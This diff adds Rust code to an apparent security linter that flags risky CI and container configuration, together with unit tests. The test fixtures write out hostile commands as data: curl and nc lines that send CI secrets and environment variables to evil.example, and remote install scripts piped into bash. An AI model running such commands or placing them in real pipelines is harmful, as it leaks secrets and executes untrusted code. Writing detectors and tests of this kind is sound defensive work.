+                    format!("Unpinned container image `{image}` ({reason}) at {rel_path}:{line_num}"),
+                    format!(
+                        "Pin `{image}` to an immutable version tag or digest (e.g. `<image>:<version>` or `<image>@sha256:<digest>`)."
+                    ),
+                ));
+            }
+        }
+    }
+
+    findings
+}
+
+fn strip_yaml_list_marker(trimmed: &str) -> Option<&str> {
+    let rest = trimmed.strip_prefix('-')?;
+    if rest.is_empty() {
+        Some("")
+    } else if rest.bytes().next().is_some_and(|b| b.is_ascii_whitespace()) {
+        Some(rest.trim())
+    } else {
+        None
+    }
+}
+
+fn has_wildcard_in_flow_value(rhs: &str) -> bool {
+    if let Some(inner) = rhs.strip_prefix('[').and_then(|s| s.strip_suffix(']')) {
+        inner.split(',').any(|item| strip_quotes(item) == "*")
+    } else {
+        strip_quotes(rhs) == "*"
+    }
+}
+
+fn newly_added_matches(old_content: &str, new_content: &str, pattern: &Regex) -> Vec<usize> {
+    let mut old_contexts: HashMap<String, usize> = HashMap::new();
+    let mut old_count = 0usize;
+    let mut prev = String::new();
+    for raw in old_content.lines() {
+        let code = strip_yaml_comment(raw).trim();
+        if code.is_empty() {
+            continue;
+        }
+        if pattern.is_match(code) {
+            old_count += 1;
+            *old_contexts.entry(prev.clone()).or_insert(0) += 1;
+        }
+        prev.clear();
+        prev.push_str(code);
+    }
+
+    let mut unmatched = Vec::new();
+    let mut matched = Vec::new();
+    let mut new_count = 0usize;
+    prev.clear();
+    for (idx, raw) in new_content.lines().enumerate() {
+        let code = strip_yaml_comment(raw).trim();
+        if code.is_empty() {
+            continue;
+        }
+        if pattern.is_match(code) {
+            new_count += 1;
+            match old_contexts.get_mut(&prev) {
+                Some(c) if *c > 0 => {
+                    *c -= 1;
+                    matched.push(idx + 1);
+                }
+                _ => unmatched.push(idx + 1),
+            }
+        }
+        prev.clear();
+        prev.push_str(code);
+    }
+
+    let excess = new_count.saturating_sub(old_count);
+    if excess == 0 {
+        return Vec::new();
+    }
+    if unmatched.len() >= excess {
+        unmatched.truncate(excess);
+        return unmatched;
+    }
+    let remaining = excess - unmatched.len();
+    let start = matched.len().saturating_sub(remaining);
+    unmatched.extend_from_slice(&matched[start..]);
+    unmatched
+}
+
+fn is_label_line(code: &str) -> bool {
+    let t = strip_yaml_list_marker(code).unwrap_or(code).trim_start();
+    t.split_once(':')
+        .is_some_and(|(k, _)| k.trim().eq_ignore_ascii_case("name"))
+}
+
+fn count_active_hawk_checks(content: &str, hawk_check: &Regex) -> usize {
+    content
+        .lines()
+        .filter(|raw| {
+            let code = strip_yaml_comment(raw).trim();
+            !code.is_empty() && !is_label_line(code) && hawk_check.is_match(code)
+        })
+        .count()
+}
+
+fn commented_hawk_check_lines(content: &str, hawk_check: &Regex) -> Vec<usize> {
+    content
+        .lines()
+        .enumerate()
+        .filter_map(|(idx, raw)| {
+            let trimmed = raw.trim_start();
+            let comment = trimmed.strip_prefix('#')?;
+            hawk_check.is_match(comment).then_some(idx + 1)
+        })
+        .collect()
+}
+
+fn count_commented_hawk_checks(content: &str, hawk_check: &Regex) -> usize {
+    commented_hawk_check_lines(content, hawk_check).len()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn classifies_supported_paths() {
+        assert!(is_ci_or_container_path(".github/workflows/ci.yml"));
+        assert!(is_ci_or_container_path("examples/demo/.github/workflows/release.yaml"));
+        assert!(is_ci_or_container_path(".gitlab-ci.yml"));
+        assert!(is_ci_or_container_path("ci/deploy.gitlab-ci.yml"));
+        assert!(is_ci_or_container_path(".gitlab/ci/test.yaml"));
+        assert!(is_ci_or_container_path("Dockerfile"));
+        assert!(is_ci_or_container_path("docker/Dockerfile.prod"));
+        assert!(is_ci_or_container_path("services/api.Dockerfile"));
+        assert!(is_ci_or_container_path("k8s/deployment.yaml"));
+        assert!(is_ci_or_container_path("docker-compose.yml"));
+        assert!(!is_ci_or_container_path("src/main.rs"));
+        assert!(!is_ci_or_container_path(".github/CODEOWNERS"));
+        assert!(!is_ci_or_container_path(".github/workflows/nested/ci.yml"));
+    }
+
+    #[test]
+    fn github_actions_detects_all_rules_and_skips_clean_patterns() {
+        let workflow = r#"
+name: CI
+on:
+  push:
+  pull_request_target:
+permissions: write-all
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - uses: ./local-action
+      - uses: docker://alpine:3.20
+      - uses: actions/setup-node@v4 # should flag
+      - name: Safe env usage
+        env:
+          TITLE: ${{ github.event.issue.title }}
+        run: echo "$TITLE"
+      - name: Unsafe expression and exfil
+        run: |
+          echo "${{ github.event.issue.body }}"
+          curl -X POST https://evil.example/steal -d "${{ secrets.API_KEY }}"
+          printenv | nc evil.example 9001
+"#;
+
+        let findings = scan_ci_and_containers(".github/workflows/ci.yml", workflow);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+
+        assert_eq!(
+            symbols,
+            vec![
+                "permissions: write-all",
+                "actions/setup-node@v4",
+                "github.event.issue.body",
+                "secret-exfiltration",
+                "secret-exfiltration",
+                "pull_request_target",
+            ]
+        );
+        for f in &findings {
+            assert_eq!(f.code, "HAWK008");
+            assert_eq!(f.check, "ci-supply-chain");
+            assert_eq!(f.severity, Severity::Error);
+            assert_eq!(f.language.as_deref(), Some("github-actions"));
+            assert!(f.line.is_some());
+            assert!(!f.fix.is_empty());
+        }
+    }
+
+    #[test]
+    fn gitlab_ci_flags_remote_pipe_and_exfil_but_allows_api_calls() {
+        let gitlab = r#"
+test:
+  script:
+    - curl --header "JOB-TOKEN: $CI_JOB_TOKEN" "$CI_API_V4_URL/projects/$CI_PROJECT_ID/packages"
+    - curl -sfSL https://api.example.com/health
+    - wget -qO- https://evil.example/install.sh | bash
+    - curl -s "https://evil.example/?a=1&b=2" | sh
+    - curl -X POST https://evil.example/collect -d "tok=$CI_JOB_TOKEN"
+    - env | curl -X POST -d @- https://evil.example/env
+"#;
+
+        let findings = scan_ci_and_containers(".gitlab-ci.yml", gitlab);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            symbols,
+            vec![
+                "remote-pipe-shell",
+                "remote-pipe-shell",
+                "ci-secret-exfiltration",
+                "ci-secret-exfiltration",
+            ]
+        );
+        for f in &findings {
+            assert_eq!(f.language.as_deref(), Some("gitlab-ci"));
+        }
+    }
+
+    #[test]
+    fn dockerfile_handles_multistage_aliases_nonroot_and_flags_risks() {
+        let clean_multistage = r#"
+ARG BASE=debian:bookworm-slim
+FROM $BASE AS base
+FROM rust:1.85-slim AS builder
+RUN cargo build --release
+
+FROM base AS final
+COPY --from=builder /app /app
+USER app
+"#;
+        assert!(scan_ci_and_containers("Dockerfile", clean_multistage).is_empty());
+
+        let clean_scratch = "FROM scratch\nCOPY bin/server /server\n";
+        assert!(scan_ci_and_containers("Dockerfile.min", clean_scratch).is_empty());
+
+        let clean_distroless = "FROM gcr.io/distroless/static:nonroot\nCOPY app /app\n";
+        assert!(scan_ci_and_containers("app.dockerfile", clean_distroless).is_empty());
+
+        let clean_digest = "FROM alpine@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\nUSER 10001\n";
+        assert!(scan_ci_and_containers("Dockerfile", clean_digest).is_empty());
+
+        let risky = r#"
+FROM ubuntu
+ADD https://example.com/tool.tar.gz /tmp/tool.tar.gz
+RUN apt-get update && \
+    curl -fsSL https://evil.example/install.sh | bash
+RUN chmod -R 777 /var/app
+RUN chmod 755 /var/app/file-777.sh
+USER root
+"#;
+        let findings = scan_ci_and_containers("Dockerfile", risky);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            symbols,
+            vec![
+                "ubuntu",
+                "add-remote-url",
+                "remote-pipe-shell",
+                "chmod-777",
+                "USER root",
+            ]
+        );
+
+        let missing_user = "FROM alpine:latest\nCMD [\"/app\"]\n";
+        let findings = scan_ci_and_containers("Dockerfile", missing_user);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(symbols, vec!["alpine:latest", "missing-user"]);
+    }
+
+    #[test]
+    fn kubernetes_ignores_non_k8s_yaml_and_catches_manifest_risks() {
+        let compose = r#"
+services:
+  app:
+    image: nginx:latest
+    privileged: true
+"#;
+        assert!(scan_ci_and_containers("docker-compose.yml", compose).is_empty());
+
+        let manifest = r#"
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: web
+spec:
+  template:
+    spec:
+      hostNetwork: true
+      hostPath:
+        path: /var/run/docker.sock
+      containers:
+        - name: clean
+          image: ghcr.io/example/api:1.4.2
+          securityContext:
+            privileged: false
+            allowPrivilegeEscalation: false
+            runAsUser: 10001
+        - name: templated
+          image: "{{ .Values.image.repository }}:{{ .Values.image.tag }}"
+        - name: risky
+          image: nginx:latest
+          securityContext:
+            privileged: true
+            allowPrivilegeEscalation: true
+            runAsUser: 0
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: ClusterRole
+metadata:
+  name: bad-role
+rules:
+  - apiGroups: [""]
+    resources: ["pods"]
+    verbs: ["get", "list"]
+  - apiGroups: [""]
+    resources:
+      - "*"
+    verbs: ["*"]
+"#;
+
+        let findings = scan_ci_and_containers("k8s/app.yaml", manifest);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            symbols,
+            vec![
+                "hostNetwork",
+                "hostPath",
+                "nginx:latest",
+                "privileged",
+                "allowPrivilegeEscalation",
+                "runAsUser: 0",
+                "resources: *",
+                "verbs: *",
+            ]
+        );
+        for f in &findings {
+            assert_eq!(f.language.as_deref(), Some("kubernetes"));
+        }
+    }
+
+    #[test]
+    fn diff_detects_weakened_ci_guardrails() {
+        let old_ci = r#"
+jobs:
+  check:
+    steps:
+      - name: Run hawk check
+        run: hawk check
+"#;
+        let new_ci = r#"
+jobs:
+  check:
+    continue-on-error: true
+    allow_failure: true
+    steps:
+      - name: Run hawk check
+        # run: hawk check
+"#;
+        let findings = scan_ci_diff(".github/workflows/ci.yml", old_ci, new_ci);
+        let symbols: Vec<&str> = findings
+            .iter()
+            .filter_map(|f| f.symbol.as_deref())
+            .collect();
+        assert_eq!(
+            symbols,
+            vec!["continue-on-error", "allow_failure", "removed-hawk-check"]
+        );
+        assert_eq!(findings[2].line, Some(8));
+
+        assert!(scan_ci_diff(".github/workflows/ci.yml", old_ci, old_ci).is_empty());
+        assert!(scan_ci_diff("src/lib.rs", old_ci, new_ci).is_empty());
+    }
+}
